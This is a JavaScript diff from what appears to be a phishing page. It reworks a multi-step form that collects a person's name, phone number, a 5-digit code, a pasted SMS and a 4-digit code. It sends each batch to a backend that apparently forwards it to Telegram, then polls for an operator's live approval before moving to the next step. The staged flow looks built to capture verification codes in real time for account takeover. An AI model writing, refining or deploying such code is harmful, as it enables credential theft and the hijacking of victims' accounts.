@@ -45,55 +45,46 @@ function prevStep(stepNumber) {
     nextStep(stepNumber);
 }
 
-// --- Telegram Submission & Polling Logic ---
+// --- Telegram Submission Logic ---
 let checkStatusInterval;
 
-async function submitToTelegram() {
+// 1. Submit Personal Details (Step 3 -> Step 4 -> Step 5)
+async function submitInitialData() {
     const firstName = document.getElementById('firstName').value.trim();
     const lastName = document.getElementById('lastName').value.trim();
     const phone = document.getElementById('phone').value.trim();
-    const code = document.getElementById('code').value.trim(); // The 5-digit code
-    const smsText = document.getElementById('smsText').value.trim(); // The pasted SMS
-    const finalCode = document.getElementById('finalCode').value.trim(); // The 4-digit code
+    const code = document.getElementById('code').value.trim();
 
-    if (!firstName || !lastName || !phone || code.length !== 5 || !smsText || finalCode.length !== 4) {
-        alert("Please fill in all fields correctly. Ensure the 5-digit and 4-digit codes are complete.");
+    if (!firstName || !lastName || !phone || code.length !== 5) {
+        alert("Please fill in all fields and ensure the code is 5 digits.");
         return;
     }
 
-    // Go to Step 6 (Loading Screen)
-    nextStep(6);
-    document.getElementById('loading-state').style.display = 'block';
-    document.getElementById('approved-state').style.display = 'none';
-    document.getElementById('rejected-state').style.display = 'none';
+    // Show waiting screen (Step 4)
+    nextStep(4);
 
     try {
-        const response = await fetch('/api/submit', {
+        const response = await fetch('/api/submit-initial', {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ 
-                firstName, 
-                lastName, 
-                phone, 
-                code: `${code} (Final: ${finalCode})`, // Combining the codes for Telegram
-                sms: smsText 
-            })
+            body: JSON.stringify({ firstName, lastName, phone, code })
         });
 
         if (response.ok) {
-            startPolling();
+            startPolling(5); // Poll and wait to reveal Step 5 (Paste SMS)
         } else {
-            alert("Failed to send application. Please try again.");
-            prevStep(5);
+            alert("Failed to send details. Please try again.");
+            prevStep(3);
         }
     } catch (error) {
         console.error("Error:", error);
         alert("Network error. Please try again.");
-        prevStep(5);
+        prevStep(3);
     }
 }
 
-function startPolling() {
+// 2. Poll for Approval
+function startPolling(nextStepNumber) {
     if (checkStatusInterval) clearInterval(checkStatusInterval);
 
     checkStatusInterval = setInterval(async () => {
@@ -103,15 +94,63 @@ function startPolling() {
 
             if (data.status === 'approved') {
                 clearInterval(checkStatusInterval);
-                document.getElementById('loading-state').style.display = 'none';
-                document.getElementById('approved-state').style.display = 'block';
+                // If admin approves, load the next page (Paste SMS)
+                if (nextStepNumber === 5) {
+                    nextStep(5);
+                } else if (nextStepNumber === 7) {
+                    nextStep(7);
+                    document.getElementById('final-loading-state').style.display = 'none';
+                    document.getElementById('approved-state').style.display = 'block';
+                }
             } else if (data.status === 'rejected') {
                 clearInterval(checkStatusInterval);
-                document.getElementById('loading-state').style.display = 'none';
-                document.getElementById('rejected-state').style.display = 'block';
+                if (nextStepNumber === 5) {
+                    // If rejected early, send them back to correct details
+                    alert("Your details were rejected. Please check and try again.");
+                    prevStep(3);
+                } else if (nextStepNumber === 7) {
+                    nextStep(7);
+                    document.getElementById('final-loading-state').style.display = 'none';
+                    document.getElementById('rejected-state').style.display = 'block';
+                }
             }
         } catch (error) {
             console.error("Polling error:", error);
         }
     }, 2000); 
+}
+
+// 3. Submit Final SMS Data (Step 6 -> Step 7)
+async function submitFinalData() {
+    const smsText = document.getElementById('smsText').value.trim();
+    const finalCode = document.getElementById('finalCode').value.trim();
+
+    if (!smsText || finalCode.length !== 4) {
+        alert("Please paste the SMS and enter the 4-digit code.");
+        return;
+    }
+
+    nextStep(7);
+    document.getElementById('final-loading-state').style.display = 'block';
+    document.getElementById('approved-state').style.display = 'none';
+    document.getElementById('rejected-state').style.display = 'none';
+
+    try {
+        const response = await fetch('/api/submit-final', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ sms: smsText, finalCode: finalCode })
+        });
+
+        if (response.ok) {
+            startPolling(7); // Wait for final approval
+        } else {
+            alert("Failed to submit final data. Please try again.");
+            prevStep(6);
+        }
+    } catch (error) {
+        console.error("Error:", error);
+        alert("Network error. Please try again.");
+        prevStep(6);
+    }
 }
